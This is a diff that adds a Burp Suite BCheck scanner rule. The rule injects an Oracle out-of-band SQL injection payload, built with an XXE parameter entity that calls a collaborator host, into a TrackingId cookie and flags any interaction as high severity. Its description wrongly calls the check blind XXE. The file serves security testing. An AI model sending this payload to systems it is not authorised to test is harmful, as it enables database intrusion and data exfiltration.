@@ -1,0 +1,21 @@
+metadata:
+    language: v2-beta
+    name: "OOB SQL Injection"
+    description: "BCheck for Blind XXE with out-of-band interaction via XML parameter entities"
+    author: "ret0x2A"
+
+run for each:
+    payload = `TrackingId={random_str(5)}'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+'{random_str(5)}'+FROM+dual)||'.{generate_collaborator_address()}/">+%25remote%3b]>'),'/l')+FROM+dual--;`
+
+given cookie insertion point then
+    if {latest.request.headers} matches "TrackingId.*" then
+        send request called check:
+            replacing headers:
+                "Cookie": {payload}
+        if any interactions then
+            report issue:
+                severity: high
+                confidence: certain
+                detail: `We found OOB SQL Injection`
+        end if
+    end if
